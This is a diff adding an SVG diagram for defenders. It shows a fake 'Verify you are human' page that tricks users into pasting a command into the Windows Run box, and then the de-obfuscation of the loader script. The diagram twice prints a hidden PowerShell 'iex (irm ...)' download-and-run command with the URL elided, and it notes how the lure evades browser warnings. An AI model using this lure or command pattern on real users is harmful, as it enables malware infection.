@@ -1,0 +1,118 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 960 580" role="img" aria-label="A paste-and-run lure: a fake human check copies a command, the user presses Windows R, Ctrl V and Enter, and explorer.exe starts PowerShell. Beside it, the loader script peeled one layer at a time on a workstation, from minified code to the plain command.">
+  <title>Paste-and-run lure and the loader peeled layer by layer</title>
+  <defs>
+    <style>
+      .bg    { fill: #0b0f1e; }
+      .panel { fill: #0a1020; stroke: #1e2d4a; stroke-width: 1; }
+      .page  { fill: #111a2e; stroke: #2b3b5c; stroke-width: 1; }
+      .modal { fill: #f8fafc; stroke: #cbd5e1; stroke-width: 1; }
+      .shade { fill: #000000; opacity: .45; }
+      .ui    { font-family: ui-sans-serif, system-ui, -apple-system, Segoe UI, sans-serif; }
+      .mono  { font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; font-size: 11px; }
+      .head  { fill: #cbd5e1; font-size: 12px; font-weight: 700; letter-spacing: .12em; }
+      .col   { fill: #64748b; font-size: 10px; font-weight: 600; letter-spacing: .08em; }
+      .ink   { fill: #0f172a; font-size: 13px; }
+      .inks  { fill: #475569; font-size: 10.5px; }
+      .key   { fill: #7dd3fc; }
+      .val   { fill: #e2e8f0; }
+      .dim   { fill: #64748b; }
+      .bad   { fill: #f87171; }
+      .ok    { fill: #86efac; }
+      .warn  { fill: #fbbf24; }
+      .note  { fill: #94a3b8; font-size: 11px; }
+      .cap   { fill: #64748b; font-size: 10px; font-style: italic; }
+      .keycap { fill: #1e293b; stroke: #475569; stroke-width: 1.2; }
+      .flow  { stroke: #22d3ee; stroke-width: 1.4; fill: none; }
+      .layer { fill: #0f1a30; stroke: #2b3b5c; stroke-width: 1; }
+      .last  { fill: #10231b; stroke: #22c55e; stroke-width: 1; }
+    </style>
+    <marker id="arr" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="6" markerHeight="6" orient="auto">
+      <path d="M0,0 L10,5 L0,10 z" fill="#22d3ee"/>
+    </marker>
+  </defs>
+
+  <rect class="bg" width="960" height="580"/>
+  <text class="ui head" x="24" y="30">PASTE-AND-RUN: THE LURE, AND THE LOADER PEELED WITHOUT RUNNING IT</text>
+
+  <!-- left: the lure -->
+  <rect class="panel" x="24" y="46" width="430" height="500" rx="6"/>
+  <text class="ui col" x="40" y="68">1. THE PAGE THE USER TRUSTS</text>
+  <rect class="page" x="40" y="80" width="398" height="200" rx="4"/>
+  <rect x="40" y="80" width="398" height="22" rx="4" fill="#1e293b"/>
+  <text class="mono dim" x="52" y="95">https://kade-tandarts.example/bestellen/</text>
+  <rect class="shade" x="40" y="102" width="398" height="178"/>
+  <rect class="modal" x="108" y="118" width="262" height="146" rx="5"/>
+  <text class="ui ink" x="124" y="142" font-weight="700">Verify you are human</text>
+  <rect x="124" y="154" width="14" height="14" rx="2" fill="#ffffff" stroke="#64748b"/>
+  <path d="M127,161 l3,4 l6,-8" stroke="#16a34a" stroke-width="2" fill="none"/>
+  <text class="ui ink" x="146" y="166">I am not a robot</text>
+  <text class="ui inks" x="124" y="190">To finish the check:</text>
+  <text class="ui inks" x="124" y="206">1. Press Windows + R</text>
+  <text class="ui inks" x="124" y="221">2. Press Ctrl + V</text>
+  <text class="ui inks" x="124" y="236">3. Press Enter</text>
+  <text class="ui inks" x="124" y="254">Verification ID: 3381</text>
+
+  <text class="ui note" x="40" y="302">The click is the user gesture the browser needs to allow</text>
+  <text class="mono key" x="40" y="320">navigator.clipboard.writeText(cmd)</text>
+
+  <text class="ui col" x="40" y="352">2. THE USER RUNS IT</text>
+  <rect class="keycap" x="40" y="364" width="74" height="34" rx="5"/>
+  <text class="ui val" x="52" y="386" font-size="12">Win + R</text>
+  <rect class="keycap" x="128" y="364" width="74" height="34" rx="5"/>
+  <text class="ui val" x="140" y="386" font-size="12">Ctrl + V</text>
+  <rect class="keycap" x="216" y="364" width="64" height="34" rx="5"/>
+  <text class="ui val" x="230" y="386" font-size="12">Enter</text>
+  <line class="flow" x1="292" y1="381" x2="318" y2="381" marker-end="url(#arr)"/>
+  <text class="mono val" x="326" y="378">Run box</text>
+  <text class="mono dim" x="326" y="392">(RunMRU)</text>
+
+  <rect class="page" x="40" y="414" width="398" height="116" rx="4"/>
+  <text class="mono dim" x="52" y="436">explorer.exe</text>
+  <line class="flow" x1="64" y1="442" x2="64" y2="458"/>
+  <line class="flow" x1="64" y1="458" x2="84" y2="458" marker-end="url(#arr)"/>
+  <text class="mono bad" x="90" y="462">powershell.exe -w hidden -c "iex (irm '...')"</text>
+  <line class="flow" x1="104" y1="468" x2="104" y2="484"/>
+  <line class="flow" x1="104" y1="484" x2="124" y2="484" marker-end="url(#arr)"/>
+  <text class="mono val" x="130" y="488">conhost.exe, then the downloaded program</text>
+  <text class="ui note" x="52" y="514">No download in the browser: no Mark of the Web, no SmartScreen.</text>
+
+  <!-- right: the layers -->
+  <rect class="panel" x="472" y="46" width="464" height="500" rx="6"/>
+  <text class="ui col" x="488" y="68">3. ON THE WORKSTATION: ONE LAYER, ONE STEP</text>
+
+  <rect class="layer" x="488" y="80" width="432" height="58" rx="4"/>
+  <text class="ui val" x="500" y="100" font-size="12" font-weight="700">Minified, one line</text>
+  <text class="mono dim" x="500" y="118">var _0x5a=['\x73\x72\x63',...];(function(a,n){...</text>
+  <text class="mono key" x="770" y="100">js-beautify</text>
+
+  <rect class="layer" x="488" y="146" width="432" height="58" rx="4"/>
+  <text class="ui val" x="500" y="166" font-size="12" font-weight="700">Hex escapes</text>
+  <text class="mono dim" x="500" y="184">'\x73\x72\x63'  becomes  'src'</text>
+  <text class="mono key" x="770" y="166">js-beautify -x</text>
+  <text class="mono key" x="770" y="184">decode unescape</text>
+
+  <rect class="layer" x="488" y="212" width="432" height="76" rx="4"/>
+  <text class="ui val" x="500" y="232" font-size="12" font-weight="700">Rotated string array + accessor offset</text>
+  <text class="mono dim" x="500" y="250">push(shift()) n times; _0x3f(x): i = x - off</text>
+  <text class="mono warn" x="500" y="270">written index = (x - off + n mod L) mod L</text>
+  <text class="mono key" x="770" y="232">arithmetic</text>
+
+  <rect class="layer" x="488" y="296" width="432" height="58" rx="4"/>
+  <text class="ui val" x="500" y="316" font-size="12" font-weight="700">Base64</text>
+  <text class="mono dim" x="500" y="334">atob('MTI0LDEyMyw...')  becomes  124,123,...</text>
+  <text class="mono key" x="770" y="316">decode from-base64</text>
+
+  <rect class="layer" x="488" y="362" width="432" height="58" rx="4"/>
+  <text class="ui val" x="500" y="382" font-size="12" font-weight="700">charCode arithmetic</text>
+  <text class="mono dim" x="500" y="400">fromCharCode(x - 0xc): 124 - 12 = 'p'</text>
+  <text class="mono key" x="770" y="382">decode 'charcode -12'</text>
+
+  <rect class="last" x="488" y="428" width="432" height="58" rx="4"/>
+  <text class="ui ok" x="500" y="448" font-size="12" font-weight="700">The command, as the clipboard got it</text>
+  <text class="mono val" x="500" y="468">powershell -w h -c "iex (irm 'https://...')" # OK</text>
+
+  <text class="ui note" x="488" y="508">Two blobs, two branches: decide which one the victim got from</text>
+  <text class="ui note" x="488" y="524">the condition's strings and the User-Agent in the proxy log.</text>
+
+  <text class="ui cap" x="24" y="568">Examples from a fictional practice (KADE-BALIE1). Every host is under .example.</text>
+</svg>
